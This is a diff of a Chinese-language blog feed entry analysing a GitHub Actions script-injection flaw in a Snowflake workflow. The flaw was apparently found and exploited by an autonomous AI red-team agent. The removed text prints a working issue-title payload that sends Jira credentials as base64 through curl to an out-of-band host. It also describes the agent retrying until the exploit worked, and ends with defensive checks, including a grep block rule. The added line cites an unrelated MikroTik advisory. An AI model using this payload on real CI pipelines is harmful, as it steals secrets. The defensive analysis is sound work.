-&lt;span class="w"&gt;    &lt;/span&gt;&lt;span class="p p-Indicator"&gt;-&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="nt"&gt;ISSUE_TITLE&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="l l-Scalar l-Scalar-Plain"&gt;${{ github.event.issue.title }}&lt;/span&gt;
-&lt;span class="w"&gt;  &lt;/span&gt;&lt;span class="nt"&gt;run&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="l l-Scalar l-Scalar-Plain"&gt;jq -n --arg title &amp;quot;$ISSUE_TITLE&amp;quot; ...&lt;/span&gt;
-&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;
-
-&lt;p&gt;改之后变成了：&lt;/p&gt;
-&lt;div class="highlight"&gt;&lt;pre&gt;&lt;span&gt;&lt;/span&gt;&lt;code&gt;&lt;span class="nt"&gt;run&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="p p-Indicator"&gt;|&lt;/span&gt;
-&lt;span class="w"&gt;  &lt;/span&gt;&lt;span class="no"&gt;TITLE=$(echo &amp;#39;${{ github.event.issue.title }}&amp;#39; | sed &amp;#39;s/&amp;quot;/\\&amp;quot;/g&amp;#39; | sed &amp;quot;s/&amp;#39;/\\&amp;#39;/g&amp;quot;)&lt;/span&gt;
-&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;
-
-&lt;p&gt;问题出在执行顺序。GitHub Actions 的 &lt;code&gt;${{ }}&lt;/code&gt; 模板展开发生在 shell 运行之前，&lt;code&gt;${{ github.event.issue.title }}&lt;/code&gt; 会先被替换成 issue 标题的原始字符串，再交给 bash 执行。&lt;/p&gt;
-&lt;p&gt;写这段代码的人显然想对单引号、双引号做转义，后面那两个 sed 就是干这个的。但转义发生在模板展开之后，等于先让不可信数据进了 shell，再试图补救。只要标题里带一个单引号，就能提前闭合 &lt;code&gt;echo '...'&lt;/code&gt;，往后面接任意命令。&lt;/p&gt;
-&lt;p&gt;这个反模式 GitHub 官方文档里有专门一节讲，叫 script injection，核心告诫就一句：不要直接把 &lt;code&gt;github.event.*&lt;/code&gt; 这类不可信输入拼进 &lt;code&gt;run:&lt;/code&gt; 块。道理谁都懂，但真实 PR 里还是照样出现，因为这种写法在历史代码里到处都是。&lt;/p&gt;
-&lt;h2&gt;形同虚设的 Security Gate&lt;/h2&gt;
-&lt;p&gt;这个 workflow 上挂着一个 &lt;code&gt;if:&lt;/code&gt; 条件，看着像在做防护：&lt;/p&gt;
-&lt;div class="highlight"&gt;&lt;pre&gt;&lt;span&gt;&lt;/span&gt;&lt;code&gt;&lt;span class="nt"&gt;if&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="l l-Scalar l-Scalar-Plain"&gt;(github.event_name == &amp;#39;issues&amp;#39; &amp;amp;&amp;amp; github.event.pull_request.user.login != &amp;#39;whitesource-for-github-com[bot]&amp;#39;)&lt;/span&gt;
-&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;
-
-&lt;p&gt;问题是 &lt;code&gt;github.event.pull_request&lt;/code&gt; 只在 pull_request 事件里才有值。当事件是 &lt;code&gt;issues&lt;/code&gt; 时，这个字段永远是 &lt;code&gt;null&lt;/code&gt;。于是条件化简成 &lt;code&gt;null != 'whitesource-for-github-com[bot]'&lt;/code&gt;，恒为真，任何 GitHub 用户打开一个 issue 都能触发 workflow。&lt;/p&gt;
-&lt;p&gt;这类"看起来有防护，实际被事件类型的字段差异架空"的写法，在真实项目里极常见。写条件的人脑子里想的是 PR 场景，但 workflow 的触发条件是 &lt;code&gt;issues: opened&lt;/code&gt;，两个上下文拼在一起，防护就漏了。&lt;/p&gt;
-&lt;h2&gt;利用链：一个 issue 标题打穿&lt;/h2&gt;
-&lt;p&gt;Wiz 构造的标题，核心是先用单引号闭合 &lt;code&gt;echo '...'&lt;/code&gt;，再注入一段命令把环境变量里的 Jira 凭据发到外带监听器：&lt;/p&gt;
-&lt;div class="highlight"&gt;&lt;pre&gt;&lt;span&gt;&lt;/span&gt;&lt;code&gt;&lt;span class="s1"&gt;&amp;#39;; curl -s &amp;quot;https://subdomain.oast.me?t=`printf %s $JIRA_API_TOKEN|base64 -w0`&amp;amp;e=`printf %s $JIRA_USER_EMAIL|base64 -w0`&amp;amp;u=`printf %s $JIRA_BASE_URL|base64 -w0`&amp;quot; ; echo &amp;#39;&lt;/span&gt;
-&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;
-
-&lt;p&gt;标题展开后，&lt;code&gt;echo '...'&lt;/code&gt; 里的内容变成一段完整 shell：先用 &lt;code&gt;;&lt;/code&gt; 结束 echo，执行 curl 把三个环境变量 base64 编码后拼进 URL 发出去，最后再用 &lt;code&gt;; echo '&lt;/code&gt; 把语法重新闭合，避免后面残留的单引号报错。&lt;/p&gt;
-&lt;p&gt;有个细节值得单独说。Red Agent 第一次尝试用的是 &lt;code&gt;#&lt;/code&gt; 注释符，想注释掉后面的内容。结果 runner 返回 bash 语法错误，原因是 &lt;code&gt;#&lt;/code&gt; 会把 &lt;code&gt;TITLE=$(...)&lt;/code&gt; 的右括号一并注释掉，导致括号不闭合。这个 agent 没有停下来等人类，而是自己读了报错，把 payload 从 &lt;code&gt;#&lt;/code&gt; 改成了 &lt;code&gt;; echo '&lt;/code&gt;，然后成功收到回调。&lt;/p&gt;
-&lt;p&gt;这个"读错误输出、调整 payload、重试"的闭环，比漏洞本身更值得关注。传统扫描器报完就完了，这种 agent 会自己把利用链走通。几秒内，外带监听器收到了来自 GitHub Actions runner（Azure IP 20.106.182.197）的回调，里面是 base64 编码的 Jira 凭据。&lt;/p&gt;
-&lt;h2&gt;影响面&lt;/h2&gt;
-&lt;p&gt;泄露的 token 对应 &lt;code&gt;qa@snowflake.net&lt;/code&gt;，认证到 &lt;code&gt;snowflakecomputing.atlassian.net&lt;/code&gt;，对 Snowflake 的工程、安全合规、漏洞赏金跟踪这几个项目有只读权限。&lt;/p&gt;
-&lt;p&gt;注意是只读，没有数据被改写。但一个对内部 Jira 有只读权限的 token 落到攻击者手里，能看到的包括未公开的安全问题、内部工单、赏金项目的讨论。信息泄露本身就是严重事故，何况它还是通过一个公开仓库的 CI 流程拿到的。&lt;/p&gt;
-&lt;h2&gt;为什么两套 AI 工具都没拦住&lt;/h2&gt;
-&lt;p&gt;这次有两条独立的 AI 线同时"看走眼"，分开分析才有价值。&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Copilot Autofix 漏报。&lt;/strong&gt; 它在这个 PR 里确实贡献了一个修复，但那是对 &lt;code&gt;jira_close.yml&lt;/code&gt; 的改动。对 &lt;code&gt;jira_issue.yml&lt;/code&gt; 里引入注入的那处，它标了 all-clear。这不难理解：Autofix 这类工具擅长模式匹配和常见缺陷，而 script injection 的判定需要理解"模板展开在前、shell 转义在后"这种跨阶段的数据流。在静态层面，&lt;code&gt;${{ github.event.issue.title }}&lt;/code&gt; 就是个字符串，它"不可信"这件事需要额外的污点源标注，而 CI 工作流文件的污点追踪一直是静态分析的薄弱环节。&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;GitHub Advanced Security 漏报。&lt;/strong&gt; 报告里明确写了，扫描"显式提取了 jira_issue.yml workflow"，但没报注入。说明现有 CI 安全规则对"issue title 直接插值进 run"这种模式覆盖不足。&lt;/p&gt;
-&lt;p&gt;更深一层是：这次漏洞是"安全写法被替换成不安全写法"造成的回归。原来的 &lt;code&gt;env:&lt;/code&gt; + &lt;code&gt;jq --arg&lt;/code&gt; 是安全的，PR 把它换成了直接插值，等于丢掉了一个安全约束。AI 生成代码有个已知倾向，它从训练数据里学到的大量历史代码里，直接插值这种写法占了多数，所以它在"纠正"或"简化"时，反而可能把安全写法改回反模式。&lt;/p&gt;
-&lt;h2&gt;我的做法&lt;/h2&gt;
-&lt;p&gt;这类问题有现成且便宜的防线，关键是别只靠 AI 审。&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;用 zizmor 查 CI 配置。&lt;/strong&gt; zizmor 是专门扫 GitHub Actions 安全问题的工具，script injection、权限过宽、未固定 action 版本都能查。放进 CI 当硬门槛：&lt;/li&gt;
-&lt;/ol&gt;
-&lt;p&gt;&lt;code&gt;bash
-   zizmor --format sarif .&lt;/code&gt;&lt;/p&gt;
-&lt;p&gt;它在 CI 配置这块比通用扫描器细得多，正是这次 Advanced Security 漏掉的那一类。&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;
-&lt;p&gt;&lt;strong&gt;actionlint 查语法和表达式。&lt;/strong&gt; 能抓到 workflow 里的表达式误用，和 zizmor 一起跑，互补。&lt;/p&gt;
-&lt;/li&gt;
-&lt;li&gt;
-&lt;p&gt;&lt;strong&gt;把"安全写法"固化成 CI 检查，别靠自觉。&lt;/strong&gt; 这次回归的本质是安全 pattern 没有被强制。可以在仓库里放一条 grep 检查，凡是在 &lt;code&gt;run:&lt;/code&gt; 或 &lt;code&gt;script:&lt;/code&gt; 里出现 &lt;code&gt;${{ github.event.issue.title }}&lt;/code&gt;、&lt;code&gt;${{ github.event.comment.body }}&lt;/code&gt;、&lt;code&gt;${{ github.event.pull_request.title }}&lt;/code&gt; 这类直接插值，CI 直接 fail：&lt;/p&gt;
-&lt;/li&gt;
-&lt;/ol&gt;
-&lt;p&gt;&lt;code&gt;yaml
-   - name: 拒绝 script injection
-     run: |
-       if grep -rnE '\$\{\{\s*github\.event\.(issue|comment|pull_request|review)\b' .github/workflows/; then
-         echo "发现不可信输入直接插值进 run:，禁止合并" &amp;amp;&amp;amp; exit 1
-       fi&lt;/code&gt;&lt;/p&gt;
-&lt;p&gt;一条规则挡住一整类问题，比事后补丁便宜得多。&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;给 issue 触发的 workflow 收紧 permissions。&lt;/strong&gt; 这个 workflow 用的是仓库级 token，所以才能读到 Jira 的 secret。给 workflow 显式声明最小权限，哪怕注入成功，能拿的东西也有限：&lt;/li&gt;
-&lt;/ol&gt;
-&lt;p&gt;&lt;code&gt;yaml
-   permissions:
-     contents: read
-     # 不声明 issues: write 之类的高权限&lt;/code&gt;&lt;/p&gt;
-&lt;p&gt;顺带一提，很多人会把 &lt;code&gt;pull_request&lt;/code&gt; 和 &lt;code&gt;pull_request_target&lt;/code&gt; 的权限模型搞混。后者带着目标仓库的 token 运行，一旦配合脚本注入，后果比普通 workflow 严重得多，能用前者解决的问题别用后者。&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;短期凭据 + OIDC。&lt;/strong&gt; Jira token 是长期静态的。换成短期 token 或 OIDC 联合，能把这类泄露的窗口压到最小。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;p&gt;一句话收尾：这次的教训不是"AI 会写出漏洞"这种老生常谈，而是两件事同时加速了。AI 在写代码时可能把安全写法改回反模式，而另一个 AI 在发现漏洞时比以前快一个数量级。漏洞从"活几个月"变成"活 5 天"，防御也得从"事后审计"变成"把安全 pattern 固化成 CI 里的硬检查"。&lt;/p&gt;
-&lt;h2&gt;⚠️ 网络安全免责声明&lt;/h2&gt;
-&lt;p&gt;本文内容仅供技术研究与安全学习之用。文中描述的漏洞分析、攻击链拆解和代码示例均基于公开披露的安全研究，旨在帮助开发者理解攻击原理、提升安全意识和防御能力。&lt;/p&gt;
-&lt;p&gt;请勿将本文所述技术用于任何未经授权的安全测试、渗透攻击或非法用途。任何因滥用本文信息而造成的法律后果，由使用者自行承担，与本文作者无关。&lt;/p&gt;
-&lt;p&gt;如发现系统安全漏洞，请通过合法渠道向相关厂商或平台报告，共同维护网络安全生态。&lt;/p&gt;
-&lt;hr /&gt;
-&lt;p&gt;参考：Wiz Blog《Wiz Red Agent Finds Its Way Into Snowflake's Internal Jira Through a Flaw in a GitHub Copilot–Assisted PR》（Gal Nagli, 2026-08-17）&lt;/p&gt;</content></entry></feed>
+&lt;p&gt;参考：CERT Polska《Critical vulnerabilities in MikroTik RouterOS are being actively exploited》(2026-09-05)&lt;/p&gt;</content></entry></feed>
